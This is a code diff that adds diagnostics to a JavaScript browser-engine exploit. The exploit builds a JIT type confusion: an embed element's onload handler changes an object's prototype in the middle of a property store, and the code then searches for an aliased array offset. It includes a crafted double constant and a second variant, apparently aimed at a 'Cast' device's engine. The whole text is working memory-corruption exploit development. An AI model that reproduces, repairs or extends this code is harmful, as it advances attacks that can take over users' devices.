@@ -49,44 +49,58 @@
 
   // ---- B. the embed trigger (gist verbatim + fired diagnostic) ------------
   var embedsFired = 0;
+  var orderLog = [];
   global_object = {};
-  function setPropertyViaEmbed(object, value, handler) {
+  function setPropertyViaEmbed(object, value, handler, attach) {
     var embed = document.createElement('embed');
     embed.onload = function () { embedsFired++; handler(); };
     embed.type = 'text/html';
     Object.setPrototypeOf(global_object, embed);
-    document.body.appendChild(embed);
+    if (attach) document.body.appendChild(embed);
+    orderLog.push(embedsFired);   // fired-count right after appendChild, BEFORE the store
     object.corrupted_prop = value;
-    embed.remove();
+    if (attach) embed.remove();
   }
-  function createCorruptedPair(value_1, value_2) {
+  function createCorruptedPair(value_1, value_2, attach) {
     var object_1 = { __proto__: global_object };
     object_1.regular_prop = 1;
     setPropertyViaEmbed(object_1, value_2, function () {
       Object.setPrototypeOf(global_object, null);
       object_1.corrupted_prop = value_1;
-    });
+    }, attach);
     var object_2 = { __proto__: global_object };
     object_2.regular_prop = 1;
     setPropertyViaEmbed(object_2, value_2, function () {
       Object.setPrototypeOf(global_object, null);
       object_2.corrupted_prop = value_1;
       object_1.regular_prop = 1.1;
-    });
+    }, attach);
     return [object_1, object_2];
   }
 
   var array = [1.1];
   array.prop = 1;
   var pair;
-  try { pair = createCorruptedPair(array, 5.8636505369363415e-270); }
+  try { pair = createCorruptedPair(array, 5.8636505369363415e-270, true); }
   catch (e) { rep('B_trigger', { error: String(e) }); return; }
   var object_1 = pair[0], object_2 = pair[1];
+
+  // End state of the corrupted pair, before any warmup.
+  rep('B0_endstate', {
+    o1_type: typeof object_1.corrupted_prop,
+    o1_isArr: Array.isArray(object_1.corrupted_prop),
+    o1_num: (typeof object_1.corrupted_prop === 'number') ? object_1.corrupted_prop : null,
+    o2_type: typeof object_2.corrupted_prop,
+    o2_isArr: Array.isArray(object_2.corrupted_prop),
+    o2_num: (typeof object_2.corrupted_prop === 'number') ? object_2.corrupted_prop : null,
+    value2_bits: hex(ftoi(5.8636505369363415e-270))
+  });
 
   function jit(object, idx, value) {
     if (value) object.corrupted_prop[idx] = value;
     return object.corrupted_prop[idx];
   }
+  rep('B0_warm0', { firstJitReturns: jit(object_1, 0, 1.1) });
   for (var i = 0; i < 100000; i++) jit(object_1, 0, 1.1);
 
   var new_arr = [13.37, 13.38];
@@ -96,13 +110,25 @@
     if (jit(object_2, i, 0) === 13.37) { idx = i; break; }
   }
   rep('B_trigger', {
-    embedsFired: embedsFired,        // 0 => embed onload never fired in Cast
+    embedsFired: embedsFired,
+    firedAtAppend: orderLog.slice(), // fired-count at each appendChild, pre-store
     idx: idx,                        // confusion offset (alias into new_arr)
-    o1_cp: typeof object_1.corrupted_prop,
-    o2_cp: typeof object_2.corrupted_prop
+    jit2_head: [0, 1, 2, 3, 4, 5, 6, 7].map(function (k) { return jit(object_2, k, 0); })
   });
   if (idx < 0) {
-    rep('FATAL', { why: 'no confusion: jit(object_2) never sees 13.37' });
+    // V2: embed never attached to the document — does the interceptor still
+    // fire mid-store, and does the confusion appear?
+    var v2;
+    try {
+      embedsFired = 0; orderLog = [];
+      var pair2 = createCorruptedPair(array, 5.8636505369363415e-270, false);
+      for (i = 0; i < 100000; i++) jit(pair2[0], 0, 1.1);
+      var idx2v = -1;
+      for (i = 0; i < 20000; i++) { if (jit(pair2[1], i, 0) === 13.37) { idx2v = i; break; } }
+      v2 = { embedsFired: embedsFired, o1_type: typeof pair2[0].corrupted_prop,
+             o2_type: typeof pair2[1].corrupted_prop, idx: idx2v };
+    } catch (e) { v2 = { error: String(e) }; }
+    rep('FATAL', { why: 'no confusion: jit(object_2) never sees 13.37', v2_unattached: v2 });
     return;
   }
 
